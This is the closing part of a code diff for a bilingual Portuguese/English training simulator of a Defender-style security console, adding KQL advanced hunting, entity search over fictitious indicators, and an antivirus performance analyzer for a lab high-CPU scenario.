+    return '<div class="card" style="margin-top:10px"><svg viewBox="0 0 '+W+' '+Ht+'" width="100%" role="img" aria-label="'+esc(vc)+'"><line x1="30" x2="'+(W-20)+'" y1="'+(Ht-20)+'" y2="'+(Ht-20)+'" stroke="#e1dfdd"/><text x="26" y="16" font-size="11" text-anchor="end" fill="#605e5c">'+mx+'</text><text x="26" y="'+(Ht-16)+'" font-size="11" text-anchor="end" fill="#605e5c">0</text><polyline fill="none" stroke="#0f6cbd" stroke-width="2.2" points="'+pts+'"/></svg><div class="muted" style="font-size:12px">'+esc(vc)+' · '+L('ao longo do tempo','over time')+'</div></div>';
+  }
+  if(r.rows.length>15)return '';
+  const mx=Math.max.apply(null,r.rows.map(x=>x[vc]))||1;
+  return '<div class="card" style="margin-top:10px">'+r.rows.map(x=>'<div style="display:flex;align-items:center;gap:8px;margin:4px 0"><div style="flex:0 0 38%;max-width:260px;font-size:13px;overflow-wrap:anywhere">'+esc(fmtV(x[kc],kc))+'</div><div style="flex:1;background:#edebe9;border-radius:3px;height:16px"><div style="width:'+Math.max(1,Math.round(x[vc]/mx*100))+'%;height:16px;background:#0f6cbd;border-radius:3px"></div></div><div style="flex:0 0 52px;text-align:right;font-weight:600;font-size:13px">'+x[vc]+'</div></div>').join('')+'</div>';
+}
+function insight(r){
+  if(!r||r.err||!r.rows.length)return '';
+  const first=r.rows[0],txt=r.cols.map(c=>sv(first[c])).join(' ');
+  if(/LabBackupAgent/i.test(txt)||/staging/i.test(txt)){
+    return '<div class="note warn" style="margin-top:10px"><b>'+L('Achado:','Finding:')+'</b> '+L('o processo <code>LabBackupAgent.exe</code> gera a maior parte das criações e modificações, todas em <code>D:\\Dados\\Backup\\staging</code> com a extensão <code>.bkp</code>. Cada gravação aciona a verificação em tempo real, e a varredura agendada percorre a mesma pasta. ','the <code>LabBackupAgent.exe</code> process generates most creations and modifications, all in <code>D:\\Dados\\Backup\\staging</code> with the <code>.bkp</code> extension. Each write triggers real-time scanning, and the scheduled scan walks the same folder. ')+'<br>'+L('<b>Próximo passo:</b> exclusão de <i>caminho</i> estreita para a pasta de staging (a opção mais segura).','<b>Next step:</b> a narrow <i>path</i> exclusion for the staging folder (the safest option).')+' <a class="btn sm" href="#defender/excl/avp1">'+L('Abrir a política de exclusões','Open the exclusion policy')+'</a></div>';
+  }
+  return '';
+}
+const caveat=()=>'<div class="note" style="margin-bottom:12px">'+L('<b>Atenção:</b> a tabela <code>DeviceFileEvents</code> real registra criação, modificação, renomeação e exclusão de arquivos, <b>não leitura</b>. Aqui, a "carga de arquivos" é medida por esses eventos, que são os que disparam a verificação em tempo real. Para ver o impacto real da verificação, use o <a href="#defender/analyzer">Analisador de desempenho</a>. Dados fictícios; o KQL é um subconjunto.','<b>Note:</b> the real <code>DeviceFileEvents</code> table records file creation, modification, rename and deletion, <b>not reads</b>. Here, "file load" is measured by those events, which are the ones that trigger real-time scanning. For the real scan impact, use the <a href="#defender/analyzer">Performance analyzer</a>. Fictitious data; KQL is a subset.')+'</div>';
+
+function huntPage(){
+  const q=UI.hq!=null?UI.hq:Q[0][2],r=UI.hres;
+  const side='<div class="card" style="flex:1 1 220px;max-width:300px;align-self:flex-start"><h2 style="margin-top:0;font-size:15px">'+L('Esquema','Schema')+'</h2>'+Object.keys(SCH).map(t=>'<details style="margin:4px 0"><summary style="cursor:pointer;font-weight:600">'+t+'</summary><div class="muted" style="font-size:12px;margin:4px 0">'+SDESC[t]()+'</div><div style="font-size:12px;overflow-wrap:anywhere" class="mono">'+SCH[t].join(', ')+'</div><button class="btn sm" type="button" style="margin-top:6px" data-act="hTab" data-arg="'+t+'">'+L('Usar tabela','Use table')+'</button></details>').join('')+'<p class="muted" style="font-size:12px">'+L('Operadores: where, project, extend, summarize, top, take, sort by, count, distinct.','Operators: where, project, extend, summarize, top, take, sort by, count, distinct.')+'</p></div>';
+  const guide='<div class="card" style="margin-bottom:12px"><h2 style="margin-top:0;font-size:15px">'+L('Roteiro: servidor com CPU alta','Walkthrough: server with high CPU')+'</h2><ol style="margin:0;padding-left:20px;line-height:1.7"><li><a href="#defender/perf/srv1">'+L('Ver o alerta e o consumo','See the alert and usage')+'</a></li><li><b>'+L('Caçar o processo (esta página, consultas 1 e 2)','Hunt the process (this page, queries 1 and 2)')+'</b></li><li><a href="#defender/excl/avp1">'+L('Criar a exclusão mais estreita','Create the narrowest exclusion')+'</a></li><li><a href="#defender/perf/srv1">'+L('Conferir que o consumo caiu (e fazer a contraprova)','Check usage dropped (and do the counter-proof)')+'</a></li></ol></div>';
+  let out='';
+  if(r){out=r.err?'<div class="note bad" style="margin-top:10px" role="alert"><b>'+L('Erro na consulta:','Query error:')+'</b> '+esc(r.err)+'</div>':
+    '<div style="margin-top:10px;display:flex;justify-content:space-between;gap:8px;flex-wrap:wrap;align-items:center"><span class="muted">'+r.rows.length+' '+L('linha(s)','row(s)')+' · '+r.ms+' ms'+(r.rows.length>200?' · '+L('mostrando 200','showing 200'):'')+'</span><button class="btn sm" type="button" data-act="hCsv">'+L('Baixar CSV','Download CSV')+'</button></div>'+
+    '<div style="overflow-x:auto">'+table(r.cols,r.rows.slice(0,200).map(x=>'<tr>'+r.cols.map(c=>'<td'+(typeof x[c]==='number'&&!(x[c]>1.5e12)?' style="text-align:right"':' class="mono" style="overflow-wrap:anywhere"')+'>'+esc(fmtV(x[c],c))+'</td>').join('')+'</tr>'),L('Nenhum resultado.','No results.'))+'</div>'+resChart(r)+insight(r)}
+  return ph(L('Caça avançada','Advanced hunting'),L('Consultas em KQL sobre os últimos 30 dias de dados dos dispositivos (aqui: 24 horas fictícias).','KQL queries over device data from the last 30 days (here: 24 fictitious hours).'),'<a class="btn" href="#defender/search">'+L('Pesquisa de entidades','Entity search')+'</a>')+caveat()+guide+
+  '<div style="display:flex;gap:12px;flex-wrap:wrap"><div style="flex:3 1 380px;min-width:0"><div class="card"><div class="field"><label for="hqS">'+L('Consultas de exemplo','Sample queries')+'</label><select id="hqS" data-change="hSample"><option value="">'+L('— escolher —','— choose —')+'</option>'+Q.map((s,i)=>'<option value="'+i+'">'+esc(s[1]())+'</option>').join('')+'</select></div><div class="field"><label for="hqT">'+L('Consulta (Ctrl+Enter executa)','Query (Ctrl+Enter runs)')+'</label><textarea id="hqT" class="mono" rows="7" spellcheck="false" data-input="hq" style="width:100%;box-sizing:border-box;font-size:13px">'+esc(q)+'</textarea></div><div class="btns"><button class="btn pri" type="button" data-act="hRun">'+L('Executar consulta','Run query')+'</button><button class="btn" type="button" data-act="hClear">'+L('Limpar','Clear')+'</button></div></div>'+out+'</div>'+side+'</div>';
+}
+IN.hq=v=>{UI.hq=v};
+CH.hSample=v=>{if(v==='')return;UI.hq=Q[+v][2];UI.hres=null;render()};
+A.hTab=t=>{UI.hq=t+'\n| where Timestamp > ago(24h)\n| take 20';UI.hres=null;render()};
+A.hClear=()=>{UI.hq='';UI.hres=null;render()};
+A.hRun=()=>{const el=document.getElementById('hqT');if(el)UI.hq=el.value;try{UI.hres=run(UI.hq)}catch(e){if(!e.kql)console.error(e);UI.hres={err:e.kql?e.message:L('Erro inesperado ao executar.','Unexpected error while running.'),rows:[],cols:[]}}audit(L('Consulta de caça avançada','Advanced hunting query'),String(UI.hq).split('\n')[0].slice(0,60));render();const o=document.querySelector('main');if(o)o.scrollTop=o.scrollTop};
+A.hCsv=()=>{if(!UI.hres||UI.hres.err)return;const b=new Blob(['\ufeff'+csvOf(UI.hres)],{type:'text/csv'}),a=document.createElement('a');a.href=URL.createObjectURL(b);a.download='caca-avancada.csv';document.body.appendChild(a);a.click();setTimeout(()=>{URL.revokeObjectURL(a.href);a.remove()},500)};
+document.addEventListener('keydown',e=>{if(e.target&&e.target.id==='hqT'&&(e.ctrlKey||e.metaKey)&&e.key==='Enter'){e.preventDefault();A.hRun()}if(e.target&&e.target.id==='sQ'&&e.key==='Enter'){e.preventDefault();A.sRun()}});
+
+/* ---------- pesquisa de entidades ---------- */
+function kind(q){
+  if(/^[a-f0-9]{32}$|^[a-f0-9]{40}$|^[a-f0-9]{64}$/i.test(q))return 'hash';
+  if(/^(\d{1,3}\.){3}\d{1,3}$/.test(q))return 'ip';
+  if(/^https?:\/\//i.test(q)||/^[a-z0-9-]+(\.[a-z0-9-]+)+$/i.test(q)&&!/\.(exe|dll|ps1|bat|docx|xlsx|pdf|bkp|log|tmp)$/i.test(q))return 'url';
+  if(/\.[a-z0-9]{2,4}$/i.test(q))return 'file';
+  if(/^(adm|svc|user|admin|administrator)/i.test(q)||q.includes('@')||q.includes('\\'))return 'user';
+  return 'device';
+}
+function plan(q,k){
+  const s=q.replace(/"/g,'');const esq='"'+s+'"';
+  const P={
+    hash:[['DeviceFileEvents','SHA256 =~ '+esq],['DeviceProcessEvents','SHA256 =~ '+esq],['DeviceEvents','SHA256 =~ '+esq]],
+    ip:[['DeviceNetworkEvents','RemoteIP == '+esq],['DeviceLogonEvents','RemoteIP == '+esq]],
+    url:[['DeviceNetworkEvents','RemoteUrl contains "'+s.replace(/^https?:\/\//i,'').split('/')[0]+'"']],
+    file:[['DeviceFileEvents','FileName =~ '+esq],['DeviceProcessEvents','FileName =~ '+esq],['DeviceEvents','FileName =~ '+esq]],
+    user:[['DeviceLogonEvents','AccountName contains '+esq],['DeviceProcessEvents','AccountName contains '+esq]],
+    device:[['DeviceInfo','DeviceName contains '+esq],['DeviceProcessEvents','DeviceName contains '+esq],['DeviceFileEvents','DeviceName contains '+esq],['DeviceNetworkEvents','DeviceName contains '+esq],['DeviceLogonEvents','DeviceName contains '+esq],['DeviceEvents','DeviceName contains '+esq]]
+  };
+  return P[k];
+}
+const KL=()=>({hash:L('Hash de arquivo','File hash'),ip:'IP',url:L('URL ou domínio','URL or domain'),file:L('Nome de arquivo','File name'),user:L('Conta de usuário','User account'),device:L('Dispositivo','Device')});
+function searchPage(){
+  const q=(UI.sq||'').trim();let body='';
+  if(q){
+    const k=kind(q),pl=plan(q,k);let tot=0;
+    const blocks=pl.map(([t,c])=>{const base=t+'\n| where '+c;let sm,rows;try{sm=run(base+'\n| summarize Eventos = count(), Dispositivos = dcount(DeviceName), Primeiro = min(Timestamp), Ultimo = max(Timestamp)').rows[0];rows=run(base+'\n| sort by Timestamp desc\n| take 5')}catch(e){return ''}
+      tot+=sm.Eventos;if(!sm.Eventos)return '';
+      return '<div class="card" style="margin-bottom:10px"><div style="display:flex;justify-content:space-between;gap:8px;flex-wrap:wrap"><h3 style="margin:0">'+t+'</h3><button class="btn sm" type="button" data-act="sHunt" data-arg="'+encodeURIComponent(base)+'">'+L('Ver na caça avançada','See in advanced hunting')+'</button></div><p class="muted" style="margin:4px 0 8px">'+sm.Eventos+' '+L('evento(s) em','event(s) on')+' '+sm.Dispositivos+' '+L('dispositivo(s)','device(s)')+' · '+L('primeiro','first')+' '+fmtV(sm.Primeiro)+' · '+L('último','last')+' '+fmtV(sm.Ultimo)+'</p><div style="overflow-x:auto">'+table(rows.cols.slice(0,7),rows.rows.map(x=>'<tr>'+rows.cols.slice(0,7).map(cn=>'<td class="mono" style="overflow-wrap:anywhere">'+esc(fmtV(x[cn],cn))+'</td>').join('')+'</tr>'))+'</div></div>'}).join('');
+    const iocs=X6.P6().ioc.filter(i=>q.toLowerCase().includes(i.val.toLowerCase())||i.val.toLowerCase().includes(q.toLowerCase())||(i.name&&i.name.toLowerCase()===q.toLowerCase()));
+    const ioHtml=iocs.length?'<div class="note warn" style="margin-bottom:10px"><b>'+L('Indicadores aplicados:','Indicators applied:')+'</b> '+iocs.map(i=>esc(i.type)+' · '+esc(i.val.length>24?i.val.slice(0,24)+'…':i.val)+' → <b>'+esc(i.action)+'</b>').join(' ; ')+' · <a href="#defender/ioc">'+L('Abrir indicadores','Open indicators')+'</a></div>':'<div class="note" style="margin-bottom:10px">'+L('Nenhum indicador cadastrado para esta entidade.','No indicator registered for this entity.')+'</div>';
+    const prev=tot===0?pill('mute',L('Sem ocorrências','No occurrences')):tot<5?pill('warn',L('Rara','Rare')):pill('info',L('Comum','Common'));
+    body='<div class="card" style="margin-bottom:10px"><dl class="kv"><dt>'+L('Tipo detectado','Detected type')+'</dt><dd>'+KL()[k]+'</dd><dt>'+L('Eventos encontrados','Events found')+'</dt><dd><b>'+tot+'</b> '+prev+'</dd></dl></div>'+ioHtml+(blocks||'<p>'+L('Nada encontrado nas tabelas fictícias para esse valor. Tente um dos exemplos.','Nothing found in the fictitious tables for this value. Try one of the examples.')+'</p>');
+  }
+  const ex=[['203.0.113.50','IP'],['malware-demo.example',L('domínio','domain')],['invoice-2026.exe',L('arquivo','file')],['LabInventario.exe',L('arquivo (falso positivo)','file (false positive)')],['LabBackupAgent.exe',L('arquivo','file')],['198.51.100.7','IP'],['LAB-SRV-ARQ01',L('dispositivo','device')],['adm.ti1',L('conta','account')]];
+  return ph(L('Pesquisa de entidades','Entity search'),L('Procure um arquivo (nome ou hash), IP, URL, domínio, conta ou dispositivo e veja por onde passou.','Look up a file (name or hash), IP, URL, domain, account or device and see where it showed up.'),'<a class="btn" href="#defender/hunting">'+L('Caça avançada','Advanced hunting')+'</a>')+
+  '<div class="card" style="margin-bottom:12px"><div class="field"><label for="sQ">'+L('Buscar','Search')+'</label><input type="text" id="sQ" value="'+esc(UI.sq||'')+'" autocomplete="off" placeholder="invoice-2026.exe, 203.0.113.50, LAB-SRV-ARQ01…"></div><div class="btns"><button class="btn pri" type="button" data-act="sRun">'+L('Pesquisar','Search')+'</button></div><div class="chips" style="margin-top:8px">'+ex.map(e=>'<button class="chip" type="button" data-act="sEx" data-arg="'+esc(e[0])+'">'+esc(e[0])+' <small class="muted">· '+esc(e[1])+'</small></button>').join('')+'</div></div>'+body;
+}
+A.sRun=()=>{const el=document.getElementById('sQ');UI.sq=el?el.value:UI.sq;if(UI.sq)audit(L('Pesquisa de entidade','Entity search'),UI.sq);render()};
+A.sEx=v=>{UI.sq=v;render()};
+A.sHunt=enc=>{UI.hq=decodeURIComponent(enc)+'\n| sort by Timestamp desc\n| take 50';UI.hres=null;location.hash='#defender/hunting';setTimeout(A.hRun,50)};
+
+/* ---------- analisador de desempenho ---------- */
+function dur(ms){const s=ms/1000,m=Math.floor(s/60);return String(Math.floor(m/60)).padStart(2,'0')+':'+String(m%60).padStart(2,'0')+':'+(s%60).toFixed(3).padStart(6,'0')}
+function analyzerPage(){
+  const n=X6.perfNow(),base={s1:49,s2:13,s3:7};
+  const sc=(cur,b)=>cur/b;
+  const mk=(name,cnt,tot)=>({name,cnt:Math.round(cnt),tot});
+  const f1=sc(n.s1,base.s1),f2=sc(n.s2,base.s2),f3=sc(n.s3,base.s3);
+  const procs=[mk('LabBackupAgent.exe',9420*f1,1860000*f1),mk('explorer.exe',1240*f3,214000*f3),mk('w3wp.exe',310,41000),mk('svchost.exe',180,22000)];
+  const paths=[mk('D:\\Dados\\Backup\\staging\\',9420*f1+3100*f2,1860000*f1+420000*f2),mk('D:\\Dados\\Compartilhado\\',1240*f3,214000*f3),mk('C:\\inetpub\\logs\\',310,41000),mk('C:\\Windows\\System32\\',180,22000)];
+  const exts=[mk('.bkp',12500*Math.max(f1,f2*.3),2280000*Math.max(f1,f2*.3)),mk('.docx',620*f3,110000*f3),mk('.xlsx',410*f3,72000*f3),mk('.log',310,41000)];
+  const tbl=(title,list,lab)=>'<div class="card" style="margin-bottom:12px"><h3 style="margin-top:0">'+title+'</h3><div style="overflow-x:auto">'+table([L('Contagem','Count'),L('Duração total','Total duration'),L('Duração média','Average duration'),lab],list.filter(x=>x.cnt>0).map(x=>'<tr><td>'+x.cnt+'</td><td class="mono">'+dur(x.tot)+'</td><td class="mono">'+dur(x.tot/x.cnt)+'</td><td class="mono" style="overflow-wrap:anywhere">'+esc(x.name)+'</td></tr>'),L('Sem impacto relevante.','No relevant impact.'))+'</div></div>';
+  return ph(L('Analisador de desempenho do antivírus','Antivirus performance analyzer'),L('Equivalente ao relatório do módulo Defender (Get-MpPerformanceReport) para o servidor LAB-SRV-ARQ01. Dados fictícios.','Equivalent to the Defender module report (Get-MpPerformanceReport) for server LAB-SRV-ARQ01. Fictitious data.'),'<a class="btn" href="#defender/perf/srv1">'+L('CPU do servidor','Server CPU')+'</a><a class="btn" href="#defender/hunting">'+L('Caça avançada','Advanced hunting')+'</a>')+
+  '<div class="card" style="margin-bottom:12px"><h3 style="margin-top:0">'+L('Como coletar de verdade (PowerShell elevado, no próprio servidor)','How to collect it for real (elevated PowerShell, on the server itself)')+'</h3><pre class="mono" style="white-space:pre-wrap;overflow-wrap:anywhere;margin:0;font-size:13px">New-MpPerformanceRecording -RecordTo C:\\Lab\\rec.etl\nGet-MpPerformanceReport -Path C:\\Lab\\rec.etl -TopProcesses 5 -TopPaths 5 -TopExtensions 5 -TopFiles 5</pre></div>'+
+  '<div class="note" style="margin-bottom:12px">'+L('<b>Leia com cuidado:</b> o relatório mostra o <i>impacto da verificação</i>, não diz o que excluir. Use como prova (quem consome e onde) e decida a exclusão mais estreita. Depois de aplicar, grave de novo e compare: é a contraprova.','<b>Read with care:</b> the report shows <i>scan impact</i>, it does not say what to exclude. Use it as evidence (who consumes and where) and decide the narrowest exclusion. After applying, record again and compare: that is the counter-proof.')+' <b>'+L('Estado atual','Current state')+':</b> CPU '+n.cpu+'% · MsMpEng '+n.ms+'%</div>'+
+  tbl(L('Principais processos','Top processes'),procs,L('Processo','Process'))+tbl(L('Principais caminhos','Top paths'),paths,L('Caminho','Path'))+tbl(L('Principais extensões','Top extensions'),exts,L('Extensão','Extension'));
+}
+
+window.V2X7=function(sub,p){
+  if(sub==='hunting')return huntPage();
+  if(sub==='search')return searchPage();
+  if(sub==='analyzer')return analyzerPage();
+  return null;
+};
+window.V2NAV7=function(a){return '<h4>'+L('Investigação','Investigation')+'</h4>'+a('defender/hunting','list',L('Caça avançada','Advanced hunting'))+a('defender/search','info',L('Pesquisa de entidades','Entity search'))+a('defender/analyzer','tools',L('Analisador de desempenho','Performance analyzer'))};
+render();
+})();
+
 </script>
 </body>
 </html>
